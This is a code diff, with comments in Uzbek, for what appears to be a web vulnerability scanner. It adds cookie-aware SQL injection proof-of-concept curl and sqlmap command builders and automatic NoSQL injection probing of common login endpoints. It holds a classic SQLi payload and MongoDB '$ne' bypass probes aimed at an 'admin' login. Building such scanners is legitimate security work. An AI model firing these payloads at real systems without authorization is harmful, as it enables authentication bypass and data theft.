@@ -144,39 +144,52 @@ def _had_new_cookie(resp):
     return bool(resp.cookies) or "set-cookie" in {k.lower() for k in resp.headers}
 
 
-def _poc_curl(url, ep, payload="1' OR '1'='1' -- "):
-    """Tasdiqlangan SQLi uchun takrorlash (reproduction) curl buyrug'i."""
+def _cookie_header(tgt):
+    """Joriy sessiya cookie'larini 'a=b; c=d' satri sifatida qaytaradi (PoC uchun)."""
+    try:
+        parts = [f"{c.name}={c.value}" for c in tgt.s.cookies]
+        return "; ".join(parts) if parts else None
+    except Exception:  # noqa: BLE001
+        return None
+
+
+def _poc_curl(url, ep, payload="1' OR '1'='1' -- ", cookie=None):
+    """Tasdiqlangan SQLi uchun takrorlash (reproduction) curl buyrug'i.
+       cookie berilsa — login ortidagi sahifa uchun sessiya qo'shiladi (-b)."""
     where = ep.get("where", "query")
     param = ep.get("param", "id")
     import shlex
     pv = payload
+    c = f" -b {shlex.quote(cookie)}" if cookie else ""
     if where == "query":
-        return f"curl -G {shlex.quote(url)} --data-urlencode {shlex.quote(param + '=' + pv)}"
+        return f"curl -G {shlex.quote(url)}{c} --data-urlencode {shlex.quote(param + '=' + pv)}"
     if where == "body":
-        return f"curl {shlex.quote(url)} --data-urlencode {shlex.quote(param + '=' + pv)}"
+        return f"curl {shlex.quote(url)}{c} --data-urlencode {shlex.quote(param + '=' + pv)}"
     if where == "json":
         import json as _j
-        return f"curl {shlex.quote(url)} -H 'Content-Type: application/json' -d {shlex.quote(_j.dumps({param: pv}))}"
+        return f"curl {shlex.quote(url)}{c} -H 'Content-Type: application/json' -d {shlex.quote(_j.dumps({param: pv}))}"
     if where == "header":
-        return f"curl {shlex.quote(url)} -H {shlex.quote(param + ': ' + pv)}"
-    return f"curl {shlex.quote(url)}"
+        return f"curl {shlex.quote(url)}{c} -H {shlex.quote(param + ': ' + pv)}"
+    return f"curl {shlex.quote(url)}{c}"
 
 
-def _sqlmap_cmd(url, ep):
-    """Tasdiqlashni mustaqil o'tkazish uchun tayyor sqlmap buyrug'i (injektsiya nuqtasiga mos)."""
+def _sqlmap_cmd(url, ep, cookie=None):
+    """Tasdiqlashni mustaqil o'tkazish uchun tayyor sqlmap buyrug'i (injektsiya nuqtasiga mos).
+       cookie berilsa — sessiya --cookie orqali uzatiladi (login ortidagi sahifa uchun)."""
     import shlex
     where = ep.get("where", "query")
     param = ep.get("param", "id")
     base = "sqlmap --batch --level=1 --risk=1"
+    c = f" --cookie={shlex.quote(cookie)}" if cookie else ""
     if where == "query":
-        return f"{base} -u {shlex.quote(url + ('&' if '?' in url else '?') + param + '=1')} -p {shlex.quote(param)}"
+        return f"{base} -u {shlex.quote(url + ('&' if '?' in url else '?') + param + '=1')} -p {shlex.quote(param)}{c}"
     if where == "body":
-        return f"{base} -u {shlex.quote(url)} --data {shlex.quote(param + '=1')} -p {shlex.quote(param)}"
+        return f"{base} -u {shlex.quote(url)} --data {shlex.quote(param + '=1')} -p {shlex.quote(param)}{c}"
     if where == "json":
-        return f"{base} -u {shlex.quote(url)} --data {shlex.quote('{\"' + param + '\":\"1*\"}')}"
+        return f"{base} -u {shlex.quote(url)} --data {shlex.quote('{\"' + param + '\":\"1*\"}')}{c}"
     if where == "header":
-        return f"{base} -u {shlex.quote(url)} --headers {shlex.quote(param + ': 1*')}"
-    return f"{base} -u {shlex.quote(url)}"
+        return f"{base} -u {shlex.quote(url)} --headers {shlex.quote(param + ': 1*')}{c}"
+    return f"{base} -u {shlex.quote(url)}{c}"
 
 
 def sqlmap_crawl_cmd(base_url, depth=2):
@@ -253,8 +266,11 @@ def check_sqli(tgt: Target, url, param, model, classes, res: ScanResult, thresho
         details["DBMS (aniqlangan)"] = v["dbms"]
     if v.get("waf"):
         details["WAF/filtr"] = "⚠️ WAF yoki filtr aniqlandi (payload bloklangan bo'lishi mumkin)"
-    details["PoC (curl)"] = _poc_curl(url, ep)
-    details["Tekshirish (sqlmap)"] = _sqlmap_cmd(url, ep)
+    _ck = _cookie_header(tgt)
+    details["PoC (curl)"] = _poc_curl(url, ep, cookie=_ck)
+    details["Tekshirish (sqlmap)"] = _sqlmap_cmd(url, ep, cookie=_ck)
+    if _ck:
+        details["eslatma"] = "Bu sahifa login ORTIDA — PoC/sqlmap buyruqlariga sessiya cookie qo'shildi (-b / --cookie)."
 
     if v["confirmed"]:
         names = ", ".join(n for n, _ in v["techniques"])
@@ -463,7 +479,61 @@ def _auto_endpoints(tgt, res=None, progress=None, seeds=None):
     if not params:
         eps.append({"type": "sqli", "path": "/search", "param": "q"})
     eps.append({"type": "idor", "path": "/profile", "param": "id", "own": 1, "others": [2, 3, 4]})
+    # NoSQL injection — login/API endpointlarni avtomatik zondlash (JSON va qavs-notatsiya)
+    nq = _nosqli_candidates(tgt, login, res)
+    if nq:
+        eps += nq
+        if res is not None:
+            res.log.append(f"{len(nq)} ta NoSQL zond nuqtasi aniqlandi: "
+                           + ", ".join(f"{e['path']}[{e['where']}]" for e in nq[:6]))
     return eps
+
+
+def _nosqli_candidates(tgt, login_path=None, res=None):
+    """Login/API endpointlarни NoSQL (MongoDB operator) injeksiyasi uchun avtomatik zondlaydi.
+       Mavjud (404/405 emas) login POST nuqtalariga json va qavs-notatsiya zondlarini qo'yadi."""
+    cands, seen = [], set()
+
+    def add(path, where):
+        key = (path.split("?")[0], where)
+        if key in seen:
+            return
+        seen.add(key)
+        cands.append({"type": "nosqli", "path": path.split("?")[0], "param": "password",
+                      "user": "username", "user_value": "admin", "where": where, "method": "POST"})
+
+    # 1) topilgan login sahifasining forma action'i (qavs-notatsiya/body)
+    probe = []
+    if login_path:
+        try:
+            r = tgt.s.get(urljoin(tgt.base_url + "/", login_path.lstrip("/")),
+                          timeout=tgt.timeout, allow_redirects=True)
+            m = FORM_RE.search(r.text)
+            if m:
+                attrs = {k.lower(): v for k, v in FORM_ATTR_RE.findall(m.group(1))}
+                act = attrs.get("action") or (login_path if login_path != "/" else "/login")
+                probe.append("/" + act.lstrip("/"))
+        except Exception:  # noqa: BLE001
+            pass
+    # 2) umumiy login POST nuqtalari
+    for p in ("/api/login", "/login", "/auth/login", "/signin", "/api/auth", "/session"):
+        probe.append(p)
+
+    for p in probe:
+        url = urljoin(tgt.base_url + "/", p.lstrip("/"))
+        try:
+            rr, _ = tgt.post(url, {"username": "zz_probe", "password": "zz_probe"})
+        except Exception:  # noqa: BLE001
+            continue
+        if rr.status_code in (404, 405):
+            continue
+        ct = rr.headers.get("content-type", "")
+        if "api" in p or "application/json" in ct:
+            add(p, "json")        # JSON tana: {"password":{"$ne":...}}
+        else:
+            add(p, "body")        # qavs-notatsiya: password[$ne]=...
+            add(p, "json")        # ba'zi formalar JSON ham qabul qiladi
+    return cands[:6]
 
 
 # --------------------------------------------------------------- Default credentials
